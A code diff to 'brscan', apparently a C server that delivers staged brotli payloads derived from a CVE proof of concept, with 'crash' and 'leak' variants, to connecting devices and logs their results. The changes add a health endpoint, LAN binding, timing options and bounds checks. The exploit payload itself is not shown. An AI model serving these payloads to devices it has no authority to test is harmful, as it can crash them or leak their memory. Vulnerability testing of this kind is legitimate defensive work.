@@ -11,7 +11,7 @@
  *   brscan serve [payload.bin|-] [port] [workers]
  *   brscan probe http://host:port/oob?force=1
  *
- * server routes: /oob /report /brscan.js /stats
+ * server routes: /oob /report /brscan.js /stats /healthz
  *
  * payload generator derived from MchinaMd57764/CVE-2026-111497-PoC (MIT).
  */
@@ -20,8 +20,10 @@
 #include <brotli/decode.h>
 #include <errno.h>
 #include <fcntl.h>
+#include <ifaddrs.h>
 #include <limits.h>
 #include <netdb.h>
+#include <net/if.h>
 #include <netinet/in.h>
 #include <netinet/tcp.h>
 #include <poll.h>
@@ -129,6 +131,9 @@ static int tag_listen, tag_timer;
 
 static int trust_proxy;
 static const char *bind_addr = "::";
+static int default_hold_ms = HOLDMS;
+static int default_tail_ms = TAILMS;
+static int64_t start_mono;
 static int64_t probe_deadline;
 static int probe_timeout_ms = PROBE_TIMEOUT_MS;
 static int probe_timed_out;
@@ -493,6 +498,7 @@ static void begin_probe(struct client *c) {
     c->sent = 0;
     c->left = 0;
     c->part = 0;
+    c->tail_wait = 0;
     __atomic_fetch_add(&nprobes, 1, __ATOMIC_RELAXED);
     watch(c, EPOLLOUT);
 }
@@ -557,6 +563,7 @@ static int step_body2(struct client *c) {
         if (c->sent >= stage2_len) return 0;
     }
 
+    if (c->sent < 0 || c->sent > stage2_len) return -1;
     if (c->sent >= stage2_len) return 0;
 
     off_t rem = stage2_len - c->sent;
@@ -723,8 +730,8 @@ static void route(struct client *c, const char *req, size_t len) {
             logf_("%s RATE-LIMIT\n", c->ip);
             return;
         }
-        c->hold_ms = query_ms(query, query_len, "hold=", 5, HOLDMS);
-        c->tail_ms = query_ms(query, query_len, "tail=", 5, TAILMS);
+        c->hold_ms = query_ms(query, query_len, "hold=", 5, default_hold_ms);
+        c->tail_ms = query_ms(query, query_len, "tail=", 5, default_tail_ms);
         logf_("%s PROBE hold=%d tail=%d\n", c->ip, c->hold_ms, c->tail_ms);
         jsonlog("{\"ts\":%lld,\"event\":\"probe\",\"ip\":\"%s\","
                 "\"variant\":\"%s\",\"hold\":%d,\"tail\":%d}\n",
@@ -767,6 +774,21 @@ static void route(struct client *c, const char *req, size_t len) {
                 (long long)epochms(), c->ip, variant_name, n, eua, ev,
                 ms, err, n > PATCHELEN ? 1 : 0);
         queue_reply(c, "204 No Content", "text/plain", "", 0, 0);
+        return;
+    }
+
+    if (path_len == 8 && memcmp(target, "/healthz", 8) == 0) {
+        char b[224];
+        int n = snprintf(b, sizeof b,
+            "{\"ok\":true,\"version\":\"%s\",\"payload\":%lld,"
+            "\"probes\":%lu,\"conns\":%lu,\"uptime\":%lld}\n",
+            BRSCAN_VERSION, (long long)payload_len,
+            __atomic_load_n(&nprobes, __ATOMIC_RELAXED),
+            __atomic_load_n(&total_conns, __ATOMIC_RELAXED),
+            (long long)((nowms() - start_mono) / 1000));
+        if (n < 0) n = 0;
+        if ((size_t)n >= sizeof b) n = (int)sizeof b - 1;
+        queue_reply(c, "200 OK", "application/json", b, (size_t)n, 0);
         return;
     }
 
@@ -922,6 +944,36 @@ static int listen_socket(int port) {
         if (ls >= 0) return ls;
     }
     return -1;
+}
+
+static void print_endpoints(int port) {
+    int wildcard = !strcmp(bind_addr, "::") || !strcmp(bind_addr, "0.0.0.0");
+    if (!wildcard) {
+        if (strchr(bind_addr, ':'))
+            logf_("open http://[%s]:%d/\n", bind_addr, port);
+        else
+            logf_("open http://%s:%d/\n", bind_addr, port);
+        return;
+    }
+
+    struct ifaddrs *ifs = NULL;
+    if (getifaddrs(&ifs) != 0) {
+        logf_("open http://127.0.0.1:%d/\n", port);
+        return;
+    }
+
+    int shown = 0;
+    for (struct ifaddrs *ifa = ifs; ifa; ifa = ifa->ifa_next) {
+        if (!ifa->ifa_addr || ifa->ifa_addr->sa_family != AF_INET) continue;
+        if (!(ifa->ifa_flags & IFF_UP) || (ifa->ifa_flags & IFF_LOOPBACK)) continue;
+        char host[INET_ADDRSTRLEN];
+        struct sockaddr_in *sin = (struct sockaddr_in *)ifa->ifa_addr;
+        if (!inet_ntop(AF_INET, &sin->sin_addr, host, sizeof host)) continue;
+        logf_("open http://%s:%d/ on the device\n", host, port);
+        shown++;
+    }
+    freeifaddrs(ifs);
+    if (!shown) logf_("open http://127.0.0.1:%d/\n", port);
 }
 
 static void *serve_loop(void *arg) {
@@ -1982,8 +2034,11 @@ static void usage(FILE *f) {
         "  brscan report <serve.jsonl> [more.jsonl...]\n\n"
         "serve options:\n"
         "  --bind ADDR      listen address, default :: (dual stack)\n"
+        "  --lan            listen on 0.0.0.0 and print the LAN links\n"
         "  --port N         port, default 8088\n"
         "  --workers N      worker threads\n"
+        "  --hold MS        pause after stage1, default 40\n"
+        "  --tail MS        pause between tail chunks, default 20\n"
         "  --trust-proxy    take the client ip from X-Forwarded-For\n"
         "  --variant NAME   stage2 offset: crash (0x2800) or leak (0x28ff, default)\n"
         "  --json-log FILE  append probe and verdict events as JSON lines\n\n"
@@ -2085,6 +2140,16 @@ int main(int argc, char **argv) {
             bind_addr = argv[++i];
         } else if (!strncmp(a, "--bind=", 7)) {
             bind_addr = a + 7;
+        } else if (!strcmp(a, "--lan")) {
+            bind_addr = "0.0.0.0";
+        } else if (!strcmp(a, "--hold") && i + 1 < argc) {
+            default_hold_ms = atoi(argv[++i]);
+        } else if (!strncmp(a, "--hold=", 7)) {
+            default_hold_ms = atoi(a + 7);
+        } else if (!strcmp(a, "--tail") && i + 1 < argc) {
+            default_tail_ms = atoi(argv[++i]);
+        } else if (!strncmp(a, "--tail=", 7)) {
+            default_tail_ms = atoi(a + 7);
         } else if (!strcmp(a, "--port") && i + 1 < argc) {
             port = atoi(argv[++i]);
             port_set = 1;
@@ -2148,6 +2213,11 @@ int main(int argc, char **argv) {
     if (nworkers > 256) nworkers = 256;
     if (!bind_addr || !*bind_addr) {
         fprintf(stderr, "empty bind address\n");
+        return 2;
+    }
+    if (default_hold_ms < 0 || default_hold_ms > 500 ||
+        default_tail_ms < 0 || default_tail_ms > 500) {
+        fprintf(stderr, "hold and tail must be between 0 and 500 ms\n");
         return 2;
     }
     if (jsonlog_path) {
@@ -2235,8 +2305,10 @@ int main(int argc, char **argv) {
         return 1;
     }
 
+    start_mono = nowms();
     logf_("brscan %s:%d, workers %d, payload %lld bytes\n",
           bind_addr, port, nworkers, (long long)payload_len);
+    print_endpoints(port);
 
     int started = 0;
     for (int i = 0; i < nworkers; i++) {
